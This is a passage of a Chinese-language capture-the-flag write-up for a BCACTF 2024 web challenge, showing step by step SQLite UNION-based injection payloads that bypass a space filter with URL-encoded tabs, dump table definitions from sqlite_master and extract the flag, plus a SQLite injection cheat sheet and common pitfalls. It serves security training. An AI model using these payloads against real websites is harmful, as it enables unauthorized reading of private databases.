-<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>1'%09UNION%09SELECT%091--
-</span></code></pre></div>
-<p><strong>只有一列。</strong>（多给几列会报错“SELECT 列数不一致”）</p>
-<h4 id="step-4sqlite"><a class="toclink" href="bcactf2024-michaelsoft-gring/#step-4sqlite">Step 4：爆表（SQLite 的关键点）</a></h4>
-<p><strong>SQLite 没有 <code>information_schema</code>，表结构存在 <code>sqlite_master</code> 里：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="mi">1</span><span class="err">'</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="n">group_concat</span><span class="p">(</span><span class="n">name</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sqlite_master</span><span class="c1">--</span>
-</span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>1'%09UNION%09SELECT%09group_concat(name)%09FROM%09sqlite_master--
-</span></code></pre></div>
-<p><strong>返回：<code>search,flag</code></strong></p>
-<p><strong>两张表：<code>search</code> 是正常业务表，<code>flag</code> 是目标。</strong></p>
-<h4 id="step-5-flag"><a class="toclink" href="bcactf2024-michaelsoft-gring/#step-5-flag">Step 5：拿 flag——两种做法</a></h4>
-<p><strong>① 直接查那一列</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="mi">1</span><span class="err">'</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="n">group_concat</span><span class="p">(</span><span class="n">flag</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">flag</span><span class="c1">--</span>
-</span></code></pre></div>
-<p><strong>② 更省事：查建表语句，一次看到表名+列名</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="mi">1</span><span class="err">'</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="n">group_concat</span><span class="p">(</span><span class="k">sql</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sqlite_master</span><span class="c1">--</span>
-</span></code></pre></div>
-<p><strong>返回类似：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="k">CREATE</span><span class="w"> </span><span class="k">TABLE</span><span class="w"> </span><span class="n">flag</span><span class="p">(</span><span class="n">flag</span><span class="w"> </span><span class="nb">TEXT</span><span class="p">)</span>
-</span></code></pre></div>
-<p><strong>看到 <code>flag(flag)</code>，就知道表名和列名都是 <code>flag</code>——一条语句搞定“爆表 + 爆列”。</strong></p>
-<p><strong>最终：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>bcactf{59L_1n1ECTeD_026821}
-</span></code></pre></div>
-<hr />
-<table>
-<thead>
-<tr>
-<th>关键点</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>数据库</td>
-<td>题目直接说是 sqlite，省掉指纹判断</td>
-</tr>
-<tr>
-<td>注入点</td>
-<td>单引号报错</td>
-</tr>
-<tr>
-<td>空格过滤</td>
-<td>用 <code>%09</code>（Tab）替代；<code>/**/</code> 不行，因为 <code>/</code> 在 URL 里是路径符</td>
-</tr>
-<tr>
-<td>列数</td>
-<td>1 列</td>
-</tr>
-<tr>
-<td>表结构</td>
-<td>SQLite 用 <code>sqlite_master</code>，字段有 <code>type</code>、<code>name</code>、<code>sql</code></td>
-</tr>
-<tr>
-<td>一次的取全</td>
-<td><code>group_concat(sql)</code> 能直接拿到建表语句</td>
-</tr>
-<tr>
-<td>注释</td>
-<td><code>--</code> 后面要跟空格（这里用 <code>--%09</code> 或直接 <code>--</code> 结尾）</td>
-</tr>
-</tbody>
-</table>
-<hr />
-<details class="note">
-<summary>SQLite 注入速查</summary>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="c1">-- 表清单</span>
-</span><span id="__span-8-2"><a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a><span class="k">SELECT</span><span class="w"> </span><span class="n">group_concat</span><span class="p">(</span><span class="n">name</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sqlite_master</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="k">type</span><span class="o">=</span><span class="s1">'table'</span>
-</span><span id="__span-8-3"><a id="__codelineno-8-3" name="__codelineno-8-3" href="#__codelineno-8-3"></a>
-</span><span id="__span-8-4"><a id="__codelineno-8-4" name="__codelineno-8-4" href="#__codelineno-8-4"></a><span class="c1">-- 建表语句（表名+列名一次看全）</span>
-</span><span id="__span-8-5"><a id="__codelineno-8-5" name="__codelineno-8-5" href="#__codelineno-8-5"></a><span class="k">SELECT</span><span class="w"> </span><span class="n">group_concat</span><span class="p">(</span><span class="k">sql</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sqlite_master</span>
-</span><span id="__span-8-6"><a id="__codelineno-8-6" name="__codelineno-8-6" href="#__codelineno-8-6"></a>
-</span><span id="__span-8-7"><a id="__codelineno-8-7" name="__codelineno-8-7" href="#__codelineno-8-7"></a><span class="c1">-- 拿数据</span>
-</span><span id="__span-8-8"><a id="__codelineno-8-8" name="__codelineno-8-8" href="#__codelineno-8-8"></a><span class="k">SELECT</span><span class="w"> </span><span class="n">group_concat</span><span class="p">(</span><span class="n">flag</span><span class="p">)</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">flag</span>
-</span></code></pre></div>
-<p><strong>SQLite 没有的东西：</strong>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a>information_schema    ✗
-</span><span id="__span-9-2"><a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a>load_file()           ✗
-</span><span id="__span-9-3"><a id="__codelineno-9-3" name="__codelineno-9-3" href="#__codelineno-9-3"></a>INTO OUTFILE          ✗（默认）
-</span></code></pre></div>
-<strong>所以 sqlite 题基本是“把库读干净”，不是 getshell。</strong></p>
-</details>
-<details class="note">
-<summary>这题踩的坑</summary>
-<p><strong>① 用 <code>/**/</code> 代替空格</strong></p>
-<p><strong>URL 里的 <code>/</code> 会被服务器当路径处理，直接致命错误</strong>，请求还没到 SQL 就挂了。<strong>这种情况下只能用 <code>%09</code> 或 <code>%0a</code>。</strong></p>
-<p><strong>② 想查 <code>information_schema</code></strong></p>
-<p><strong>SQLite 里根本没有这张表。</strong>表结构在 <code>sqlite_master</code>。</p>
-<p><strong>③ 只爆表不爆列</strong></p>
-<p><strong><code>group_concat(sql)</code> 一条就能同时拿到表名和列名</strong>，比先爆表再爆列少两步。</p>
-<p><strong>④ payload 忘记以 <code>1'</code> 开头</strong></p>
-<p><strong>前面的 <code>1'</code> 是用来闭合原查询的引号的</strong>，单写 <code>UNION SELECT</code> 拼进去是语法错误。</p>
 </details>
     
     
